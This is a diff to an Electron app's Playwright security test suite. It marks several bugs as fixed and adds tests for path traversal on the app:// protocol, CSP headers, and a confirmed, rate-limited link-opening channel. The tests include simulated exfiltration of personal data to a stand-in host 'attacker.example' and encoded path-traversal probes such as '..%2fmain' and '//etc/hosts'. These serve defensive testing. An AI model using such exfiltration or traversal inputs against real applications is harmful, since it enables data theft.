@@ -192,11 +192,10 @@ test.describe('attacker with renderer script execution', () => {
     expect(r.violations).toEqual(['connect-src', 'img-src']);
   });
 
-  // B0-B01: will-navigate and setWindowOpenHandler pass *every* https URL to shell.openExternal, with
-  // no user gesture, confirmation or rate limit. connect-src blocks fetch/XHR/beacon, but injected
-  // script can still exfiltrate data to any host through the system browser.
+  // B0-B01 (fixed): will-navigate and setWindowOpenHandler used to pass *every* https URL to
+  // shell.openExternal, with no confirmation or rate limit. Now they open nothing; links go only
+  // through the rate-limited, confirmed `app.openExternal` channel.
   test('B0-B01: programmatic navigation/window.open does not silently open the system browser', async () => {
-    test.fail(true, 'B0-B01 open');
     const before = (await opened()).length;
     await page.evaluate(() => {
       const loot = encodeURIComponent('salary=95000;email=anne@example.com');
@@ -209,6 +208,140 @@ test.describe('attacker with renderer script execution', () => {
     await page.waitForTimeout(500);
     expect((await opened()).slice(before)).toEqual([]);
   });
+
+  test('app:// serves only files inside the renderer dir', async () => {
+    const r = await page.evaluate(async () => {
+      const probe = async (u: string) => {
+        try {
+          const res = await fetch(u);
+          return `${res.status}`;
+        } catch {
+          return 'error';
+        }
+      };
+      return {
+        index: await probe('app://rozgar/index.html'),
+        root: await probe('app://rozgar/'),
+        traversal: await probe('app://rozgar/../main/index.js'),
+        encoded: await probe('app://rozgar/%2e%2e/main/index.js'),
+        encodedSlash: await probe('app://rozgar/..%2fmain%2findex.js'),
+        backslash: await probe('app://rozgar/..%5cmain%5cindex.js'),
+        absolute: await probe('app://rozgar//etc/hosts'),
+        otherHost: await probe('app://evil/index.html'),
+        missing: await probe('app://rozgar/nope.js'),
+      };
+    });
+    expect(r.index).toBe('200');
+    expect(r.root).toBe('200');
+    // `..` is normalized away by the URL parser (stays inside the root) or rejected; never main/.
+    for (const k of ['traversal', 'encoded', 'encodedSlash', 'backslash', 'absolute', 'otherHost', 'missing'] as const) {
+      expect(r[k], k).not.toBe('200');
+    }
+  });
+
+  test('app:// responses carry the CSP header and correct MIME types', async () => {
+    const r = await page.evaluate(async () => {
+      const html = await fetch('app://rozgar/index.html');
+      const script = document.querySelector<HTMLScriptElement>('script[src]')!.src;
+      const js = await fetch(script);
+      return {
+        htmlType: html.headers.get('content-type'),
+        csp: html.headers.get('content-security-policy'),
+        jsType: js.headers.get('content-type'),
+        nosniff: js.headers.get('x-content-type-options'),
+      };
+    });
+    expect(r.htmlType).toMatch(/^text\/html/);
+    expect(r.jsType).toMatch(/^text\/javascript/);
+    expect(r.nosniff).toBe('nosniff');
+    expect(r.csp).toContain("frame-ancestors 'none'");
+    expect(r.csp).toContain("script-src 'self'");
+  });
+});
+
+test.describe('app.openExternal (B0-B01)', () => {
+  let app: ElectronApplication;
+  let page: Page;
+  let done: () => Promise<void>;
+  let opened: () => Promise<string[]>;
+
+  test.beforeAll(async () => {
+    ({ app, page, done } = await launch(appRoot));
+    opened = await recordOpenExternal(app);
+    // Drive the native confirm dialog: record the prompt and answer from a queue (0 = open, 1 = cancel).
+    await app.evaluate(({ dialog }) => {
+      const g = globalThis as Record<string, unknown>;
+      g['__prompts'] = [];
+      g['__answers'] = [];
+      const fake = (...args: unknown[]) => {
+        const opts = args.find((a) => typeof a === 'object' && a !== null && 'buttons' in a) as Electron.MessageBoxOptions;
+        (g['__prompts'] as string[]).push(`${opts.message}|${opts.detail ?? ''}`);
+        const response = (g['__answers'] as number[]).shift() ?? 1;
+        return Promise.resolve({ response, checkboxChecked: false });
+      };
+      dialog.showMessageBox = fake;
+    });
+  });
+  test.afterAll(async () => done());
+
+  const prompts = () => app.evaluate(() => (globalThis as Record<string, unknown>)['__prompts'] as string[]);
+  const answer = (...a: number[]) =>
+    app.evaluate((_e, list) => {
+      ((globalThis as Record<string, unknown>)['__answers'] as number[]).push(...list);
+    }, a);
+  const call = (url: unknown) =>
+    page.evaluate(async (u) => {
+      try {
+        return await window.rozgar.app.openExternal({ url: u as string });
+      } catch (e) {
+        return (e as Error).message;
+      }
+    }, url);
+
+  test('allowlisted hosts open without a dialog; others ask, showing the host; then rate limit', async () => {
+    expect(await call('https://boards.greenhouse.io/acme/jobs/1')).toEqual({ opened: true });
+    expect(await prompts()).toEqual([]);
+
+    await answer(1); // cancel
+    expect(await call('https://attacker.example/c?d=secret')).toEqual({ opened: false });
+    await answer(0); // open
+    expect(await call('https://blog.example.org/post')).toEqual({ opened: true });
+
+    const p = await prompts();
+    expect(p).toHaveLength(2);
+    expect(p[0]).toContain('attacker.example');
+    expect(p[1]).toContain('blog.example.org');
+    expect(await opened()).toEqual(['https://boards.greenhouse.io/acme/jobs/1', 'https://blog.example.org/post']);
+
+    // 4th request within a minute is refused before any dialog or open.
+    const r = await call('https://www.linkedin.com/jobs/view/1');
+    expect(r).toContain("RozgarIpcError:FAILED:Too many links");
+    expect(await prompts()).toHaveLength(2);
+    expect(await opened()).toHaveLength(2);
+  });
+});
+
+test.describe('app.openExternal rejects unsafe URLs', () => {
+  test('non-https and credentialed URLs never open', async () => {
+    const { app, page, done } = await launch(appRoot);
+    try {
+      const opened = await recordOpenExternal(app);
+      for (const url of ['http://example.com', 'https://u:p@greenhouse.io/x']) {
+        const message = await page.evaluate(async (u) => {
+          try {
+            await window.rozgar.app.openExternal({ url: u });
+            return 'resolved';
+          } catch (e) {
+            return (e as Error).message;
+          }
+        }, url);
+        expect(message).toContain('RozgarIpcError:FAILED:Only https links');
+      }
+      expect(await opened()).toEqual([]);
+    } finally {
+      await done();
+    }
+  });
 });
 
 /**
@@ -217,13 +350,14 @@ test.describe('attacker with renderer script execution', () => {
  */
 test.describe('install path with special characters', () => {
   const base = join(appRoot, 'out', 'e2e-path-probe');
-  const cases: [string, string | null][] = [
-    ['unicode ü é', null],
-    ['hash #1', null],
-    ['semi;colon', null],
-    ['B0-B03 [brackets]', 'B0-B03'],
-    ['B0-B03 tilde~', 'B0-B03'],
-    ['B0-B04 pct%41', 'B0-B04'],
+  const cases: [string][] = [
+    ['unicode ü é'],
+    ['hash #1'],
+    ['semi;colon'],
+    ['B0-B03 [brackets]'],
+    ['B0-B03 tilde~'],
+    ['B0-B04 pct%41'],
+    ['pct%2e%2e'],
   ];
 
   test.beforeAll(() => {
@@ -239,12 +373,13 @@ test.describe('install path with special characters', () => {
   });
   test.afterAll(() => rmSync(base, { recursive: true, force: true }));
 
-  for (const [dir, bug] of cases) {
+  // B0-B03 / B0-B04 (fixed): the renderer is served from app://rozgar, so the install path no longer
+  // appears in any URL.
+  for (const [dir] of cases) {
     test(`ping works from "${dir}"`, async () => {
-      if (bug) test.fail(true, `${bug} open`);
       const { page, done } = await launch(join(base, dir));
       try {
-        expect(page.url()).toMatch(/^file:.*\/renderer\/index\.html$/);
+        expect(page.url()).toBe('app://rozgar/index.html');
         expect(await page.evaluate(() => window.rozgar.app.ping())).toBe('pong');
       } finally {
         await done();
